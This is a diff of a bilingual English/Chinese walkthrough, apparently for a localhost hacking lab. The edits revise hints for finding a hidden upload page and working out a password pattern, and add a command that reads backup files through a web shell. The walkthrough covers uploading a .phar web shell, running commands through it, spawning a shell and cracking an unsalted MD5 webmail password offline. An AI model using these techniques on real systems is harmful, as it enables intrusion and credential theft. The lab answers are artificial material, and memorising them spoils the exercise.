@@ -28,9 +28,9 @@ RELAY 與 ARCHIVE 沒有對外 host port，只能透過 FRONTIER 上的 shell �
 
 ## 1. Initial foothold — upload a `.phar` web shell / 初始立足點——上傳 `.phar` web shell
 
-**EN.** The intake page lives at `?page=upload` but is no longer linked from the nav, so find it with content discovery first:
+**EN.** The intake page lives at `?page=upload` but is no longer linked from the nav. Ticket SUP-3306 says it still opens under its old name, Upload, the same way as every other page. Content discovery finds it too:
 
-**ZH.** 上傳頁在 `?page=upload`，但已從導覽列拿掉，先用目錄/參數掃描找出來：
+**ZH.** 上傳頁在 `?page=upload`，但已從導覽列拿掉。工單 SUP-3306 說它改名前叫「上傳」，網址沒改，開法跟其他頁一樣。掃描也找得到：
 
 ```bash
 ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt \
@@ -54,6 +54,9 @@ curl -s -F 'file=@shell.phar' 'http://localhost:8080/?page=upload'
 # Execute — the file is served from /uploads/ and run through the phar handler
 curl -s 'http://localhost:8080/uploads/shell.phar?c=id'
 # uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+# What the index cards on the case pages point to
+curl -s 'http://localhost:8080/uploads/shell.phar?c=cat+/var/backups/roster/intake/*'
 ```
 
 **EN.** Things that do **not** work (verified): any `.php*`/`.phtml`/`.pht` name is rejected with "file type not permitted"; a bare `.phar` with no image header is rejected by `getimagesize()`; `.phtm`, `.inc` and `.php.jpg` are rejected the same way. `/uploads/` and `/notes/` both return **403** (directory listing is off), so you cannot browse them — you must know or guess the filename.
@@ -81,9 +84,9 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 ## 3. Crack the webmail MD5 → webmail login / 破解 webmail MD5 → 登入 webmail
 
-**EN.** From the `www-data` shell, read the webmail source. Credentials are stored as **unsalted MD5** in `/opt/webmail/webmail.py` (`USERS = { "sysadmin": "5c7da212ccd2405e03e3857b5223e504", ... }`, compared with `hashlib.md5(pw.encode()).hexdigest()`). The password is in no wordlist. Its shape comes from the public site: ticket SUP-3266 shows a Records login card as `B4-4120-` plus eight digits (building, extension, random number), `todo.txt` says `sysadmin` is the Helpdesk's shared login, and the directory puts the Helpdesk in Building 2 on extension 4301. Crack it offline with that mask. The mail itself (`content.py`) is readable only by the `webmail` account.
+**EN.** From the `www-data` shell, read the webmail source. Credentials are stored as **unsalted MD5** in `/opt/webmail/webmail.py` (`USERS = { "sysadmin": "5c7da212ccd2405e03e3857b5223e504", ... }`, compared with `hashlib.md5(pw.encode()).hexdigest()`). The password is in no wordlist. Its shape comes from the public site: `accounts.txt` (linked under Support Tickets) gives the template as building, extension and eight random digits, and says `sysadmin` is the Helpdesk's shared login; the directory puts the Helpdesk in Building 2 on extension 4301. Crack it offline with that mask. The mail itself (`content.py`) is readable only by the `webmail` account.
 
-**ZH.** 在 `www-data` shell 裡讀 webmail 原始碼。帳密在 `/opt/webmail/webmail.py` 裡存成**無鹽 MD5**（`USERS = { "sysadmin": "5c7da212ccd2405e03e3857b5223e504", ... }`，用 `hashlib.md5(pw.encode()).hexdigest()` 比對）。密碼不在任何字典檔裡，要先從公開網站推出格式：登入卡的格式：工單 SUP-3266 裡一張 Records 的卡印著 `B4-4120-` 加八個數字，對照通訊錄（Records 在 Building 4，分機 4120）就知道是「大樓-分機-八位隨機數字」。`todo.txt` 說 `sysadmin` 是開給服務台共用的帳號、還在用當初那張卡；服務台在 Building 2，分機 4301。所以密碼是 `B2-4301-` 加八個數字。再用這個 mask 離線破解。信件內容（`content.py`）只有 `webmail` 帳號讀得到。
+**ZH.** 在 `www-data` shell 裡讀 webmail 原始碼。帳密在 `/opt/webmail/webmail.py` 裡存成**無鹽 MD5**（`USERS = { "sysadmin": "5c7da212ccd2405e03e3857b5223e504", ... }`，用 `hashlib.md5(pw.encode()).hexdigest()` 比對）。密碼不在任何字典檔裡，要先從公開網站推出格式：`accounts.txt`（支援工單頁的共用筆記有連結）寫明範本是「大樓-分機-八個隨機數字」，舉 Records 的 `B4-4120-` 為例，並說 `sysadmin` 是服務台的共用帳號、還在用當初那張卡。通訊錄上服務台在 Building 2，分機 4301，所以密碼是 `B2-4301-` 加八個數字。工單 SUP-3266 與 `todo.txt` 是同一件事的旁證。再用這個 mask 離線破解。信件內容（`content.py`）只有 `webmail` 帳號讀得到。
 
 ```bash
 cat /opt/webmail/webmail.py | grep -A3 USERS
